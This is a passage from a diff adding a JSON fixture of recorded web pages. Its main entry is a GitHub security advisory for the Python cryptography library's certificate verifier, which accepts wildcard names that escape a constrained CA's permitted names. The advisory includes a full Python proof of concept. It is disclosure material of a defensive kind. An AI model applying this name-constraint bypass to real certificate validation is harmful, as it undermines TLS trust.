back later."
+    },
+    "https://github.com/pyca/cryptography/security/advisories/GHSA-m2h6-j472-rp4c": {
+      "text": "python-cryptography verifier accepts wildcard DNS names allowing escape from permittedSubtrees \u00b7 Advisory \u00b7 pyca/cryptography \u00b7 GitHubpip\n\nRepository navigation\npython-cryptography verifier accepts wildcard DNS names allowing escape from permittedSubtrees\nLow\nalex\npublished\nGHSA-m2h6-j472-rp4c\nJul 31, 2026\nPackage\ncryptography\n(pip)\nAffected versions\n<=48.0.0\nPatched versions\n>=49.0.0\nDescription\nSummary\nIf an intermediate constrained CA permits the DNS name foo.example.com, and the leaf certificate has a wildcard in its DNS SAN of *.example.com, python-cryptography's verifier accepts which allows escaping outside of the permitted names.\nPoC\n#!/usr/bin/env python3\n\"\"\"Standalone PoC: pyca's DNSConstraint::matches admits a too-broad wildcard SAN.\nSetup:\nSub-CA permitted constraint: dNSName = foo.example.com\nLeaf SAN: dNSName = *.example.com\nExpected: rejection (RFC 5280 \u00a74.2.1.10 + standard wildcard semantics).\nObserved: pyca accepts; further, asks server-verifier whether the leaf is\nauthoritative for `bar.example.com` and pyca answers yes \u2014 a sub-CA scope\nescape.\n\"\"\"\nimport datetime\nfrom cryptography import x509\nfrom cryptography.x509.oid import NameOID\nfrom cryptography.hazmat.primitives import hashes\nfrom cryptography.hazmat.primitives.asymmetric import ec\nfrom cryptography.x509.verification import (\nPolicyBuilder, Store, ExtensionPolicy, Criticality, VerificationError,\n)\nnow = datetime.datetime(2027, 1, 1, tzinfo=datetime.timezone.utc)\nday = datetime.timedelta(days=1)\ndef build(subject, issuer, key, issuer_key, ca, exts=()):\nb = (x509.CertificateBuilder()\n.subject_name(subject).issuer_name(issuer)\n.public_key(key.public_key())\n.serial_number(x509.random_serial_number())\n.not_valid_before(now - 30 * day)\n.not_valid_after(now + 3650 * day)\n.add_extension(x509.BasicConstraints(ca=ca, path_length=None), critical=True))\nfor e, c in exts:\nb = b.add_extension(e, c)\nreturn b.sign(issuer_key, hashes.SHA256())\n# Root\nrk = ec.generate_private_key(ec.SECP256R1())\nrn = x509.Name([x509.NameAttribute(NameOID.COMMON_NAME, \"Test Root\")])\nroot = build(rn, rn, rk, rk, True)\n# Sub-CA constrained to foo.example.com\nsk = ec.generate_private_key(ec.SECP256R1())\nsn = x509.Name([x509.NameAttribute(NameOID.COMMON_NAME, \"Sub-CA\")])\nnc = x509.NameConstraints(\npermitted_subtrees=[x509.DNSName(\"foo.example.com\")],\nexcluded_subtrees=None,\n)\nsub = build(sn, rn, sk, rk, True, [(nc, True)])\n# Leaf with SAN *.example.com (over-broad relative to the constraint)\nlk = ec.generate_private_key(ec.SECP256R1())\nln = x509.Name([x509.NameAttribute(NameOID.COMMON_NAME, \"Leaf\")])\nsan = x509.SubjectAlternativeName([x509.DNSName(\"*.example.com\")])\nleaf = build(ln, sn, lk, sk, False, [(san, False)])\n# Policies\nca_pol = ExtensionPolicy.permit_all().require_present(\nx509.BasicConstraints, Criticality.AGNOSTIC, None,\n)\nee_pol = ExtensionPolicy.permit_all().require_present(\nx509.SubjectAlternativeName, Criticality.AGNOSTIC, None,\n)\nv = (\nPolicyBuilder()\n.store(Store([root]))\n.time(now)\n.extension_policies(ca_policy=ca_pol, ee_policy=ee_pol)\n.build_server_verifier(x509.DNSName(\"bar.example.com\"))\n)\ntry:\nv.verify(leaf, [sub])\nprint(\"BUG: pyca trusted leaf as bar.example.com though sub-CA was constrained to foo.example.com\")\nexcept VerificationError as e:\nprint(f\"EXPECTED: VerificationError: {e}\")\nImpact\nAcceptance of invalid certificate chain.\nSeverity\nLow\nCVE ID\nCVE-2026-69248\nWeaknesses\nWeakness\nCWE-295\nImproper Certificate Validation\nThe product does not validate, or incorrectly validates, a certificate.\nLearn more on MITRE.\nCredits\nrandombit\nReporter\nwoodruffw\nRemediation developer"
+    },
+    "https://nvd.nist.gov/vuln/detail/CVE-2026-69248": {
+      "redirect_to": "https://nvd.nist.gov/vuln/detail/cve-2026-69248"
+    },
+    "https://nvd.nist.gov/vuln/detail/cve-2026-69248": {
+      "text": "NVD - Home"
+    }
+  },
+  "recorded_at": "2026-12-12"
+}
